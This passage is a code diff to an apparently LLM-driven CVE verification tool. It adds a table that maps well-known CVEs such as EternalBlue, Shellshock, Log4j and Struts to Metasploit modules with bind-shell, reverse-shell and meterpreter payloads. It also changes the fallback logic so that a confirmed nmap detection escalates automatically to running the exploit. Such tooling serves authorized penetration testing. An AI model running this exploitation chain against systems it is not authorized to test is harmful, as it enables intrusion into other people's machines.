+            "CVE-2008-0166": {
+                "name": "exploit/multi/ssh/sshexec",
+                "description": "SSH User Code Execution (for weak key exploitation)",
+                "payload": "cmd/unix/bind_perl",
+                "note": "Requires weak key from Debian OpenSSL vulnerability",
+            },
+            # Web vulnerabilities
+            "CVE-2014-6271": {
+                "name": "exploit/multi/http/apache_mod_cgi_bash_env",
+                "description": "Apache mod_cgi Bash Environment Variable Injection (Shellshock)",
+                "payload": "cmd/unix/reverse_bash",
+            },
+            "CVE-2017-5638": {
+                "name": "exploit/multi/http/struts2_content_type_ognl",
+                "description": "Apache Struts Jakarta Multipart Parser OGNL Injection",
+                "payload": "cmd/unix/bind_perl",
+            },
+            # SMB vulnerabilities
+            "CVE-2017-0144": {
+                "name": "exploit/windows/smb/ms17_010_eternalblue",
+                "description": "MS17-010 EternalBlue SMB Remote Windows Kernel Pool Corruption",
+                "payload": "windows/x64/meterpreter/bind_tcp",
+            },
+            "CVE-2008-4250": {
+                "name": "exploit/windows/smb/ms08_067_netapi",
+                "description": "MS08-067 Microsoft Server Service Relative Path Stack Corruption",
+                "payload": "windows/meterpreter/bind_tcp",
+            },
+            # Java/Log4j vulnerabilities
+            "CVE-2021-44228": {
+                "name": "exploit/multi/http/log4j_jndi_injection",
+                "description": "Log4j JNDI Injection RCE",
+                "payload": "java/meterpreter/bind_tcp",
+            },
+            # Distcc
+            "CVE-2004-2687": {
+                "name": "exploit/unix/misc/distcc_exec",
+                "description": "DistCC Daemon Command Execution",
+                "payload": "cmd/unix/bind_perl",
+            },
+            # PostgreSQL
+            "CVE-2019-9193": {
+                "name": "exploit/multi/postgres/postgres_copy_from_program_cmd_exec",
+                "description": "PostgreSQL COPY FROM PROGRAM Command Execution",
+                "payload": "cmd/unix/bind_perl",
+            },
+            # Tomcat
+            "CVE-2017-12617": {
+                "name": "exploit/multi/http/tomcat_jsp_upload_bypass",
+                "description": "Tomcat JSP Upload Bypass RCE",
+                "payload": "java/meterpreter/bind_tcp",
+            },
+            # R services
+            "CVE-1999-0651": {
+                "name": "exploit/unix/misc/distcc_exec",  # Similar to distcc
+                "description": "Remote Shell Services Exploitation",
+                "payload": "cmd/unix/bind_perl",
+                "note": "rsh/rlogin services - may require credential guessing",
+            },
+        }
+
+        cve_id = cve.cve_id.upper()
+        return cve_module_map.get(cve_id)
+
+    def _create_default_exploit_plan(self, cve: CVECandidate, module_info: Dict) -> dict:
+        """Create a default exploitation plan from known module info."""
+        return {
+            "tool": "metasploit_exploit",
+            "params": {
+                "module": module_info.get("name"),
+                "target": cve.target,
+                "port": cve.port,
+                "payload": module_info.get("payload", "cmd/unix/bind_perl"),
+                "lport": 4444,
+            },
+            "rationale": f"Using known module mapping: {module_info.get('description', 'Known exploit')}",
+            "expected_result": "Shell or session established",
+        }
+
+    def _validate_and_fix_exploit_plan(
+        self,
+        plan: dict,
+        cve: CVECandidate,
+        available_modules: List[Dict],
+        known_module: Optional[Dict],
+    ) -> dict:
+        """Validate and fix exploitation plan parameters."""
+        params = plan.get("params", {})
+
+        # Ensure tool is metasploit_exploit
+        plan["tool"] = "metasploit_exploit"
+
+        # Ensure target and port are set
+        if "target" not in params or not params["target"]:
+            params["target"] = cve.target
+        if "port" not in params or not params["port"]:
+            params["port"] = cve.port
+
+        # Ensure lport is set for bind payloads
+        if "lport" not in params:
+            params["lport"] = 4444
+
+        # Validate module path
+        module = params.get("module", "")
+        if not module or module == "EXACT_MODULE_PATH" or "EXACT_MODULE" in module:
+            # LLM didn't provide a valid module, use fallback
+            if available_modules:
+                params["module"] = available_modules[0].get(
+                    "name", available_modules[0].get("fullname", "")
+                )
+                params["payload"] = available_modules[0].get("payload", "cmd/unix/bind_perl")
+            elif known_module:
+                params["module"] = known_module.get("name")
+                params["payload"] = known_module.get("payload", "cmd/unix/bind_perl")
+
+        # Ensure payload is set
+        if "payload" not in params or not params["payload"]:
+            # Default to Unix bind shell for Linux targets
+            params["payload"] = "cmd/unix/bind_perl"
+
+        plan["params"] = params
+        return plan
+
     def _try_fallback_verification(
         self,
         cve: CVECandidate,
@@ -1376,13 +1900,15 @@ class CVEVerifier:
         force: bool,
     ) -> Optional[dict]:
         """
-        Try alternative verification method if primary method was inconclusive
+        Try alternative verification method if primary method was inconclusive.
+        IMPORTANT: Now includes escalation from detection to exploitation.
         """
-        # Define fallback strategy
+        # Define fallback/escalation strategy
+        # Key change: nmap_scan -> metasploit_exploit for exploitation escalation
         fallback_map = {
-            "metasploit_exploit": "nmap_scan",
-            "nmap_scan": "patch_check",
-            "patch_check": None,
+            "metasploit_exploit": "nmap_scan",  # If exploit fails, try detection
+            "nmap_scan": "metasploit_exploit",  # If detection confirms, try exploit
+            "patch_check": "nmap_scan",
         }
 
         fallback_tool = fallback_map.get(primary_tool)
@@ -1394,9 +1920,7 @@ class CVEVerifier:
 
         try:
             # Generate fallback plan
-            fallback_plan = self._generate_fallback_plan(
-                cve, fallback_tool, model_name
-            )
+            fallback_plan = self._generate_fallback_plan(cve, fallback_tool, model_name)
             if not fallback_plan:
                 return None
 
@@ -1408,12 +1932,12 @@ class CVEVerifier:
             # Execute fallback tool
             params = fallback_plan.get("params", {})
             if not isinstance(params, dict):
-                self.logger.error(f"Fallback params is not a dict: {type(params)} - {str(params)[:100]}")
+                self.logger.error(
+                    f"Fallback params is not a dict: {type(params)} - {str(params)[:100]}"
+                )
                 return None
-                
-            tool_result = self._execute_with_retry(
-                fallback_tool, params, cve, force
-            )
+
+            tool_result = self._execute_with_retry(fallback_tool, params, cve, force)
 
             # Log fallback result to RAG
             if self.rag_manager and tool_result.output:
@@ -1434,9 +1958,7 @@ class CVEVerifier:
 
             # Only accept fallback if it provides better confidence
             if evaluation["confidence"] > 70:
-                evaluation["evidence"].append(
-                    f"Verified using fallback method: {fallback_tool}"
-                )
+                evaluation["evidence"].append(f"Verified using fallback method: {fallback_tool}")
                 return evaluation
 
         except Exception as e:
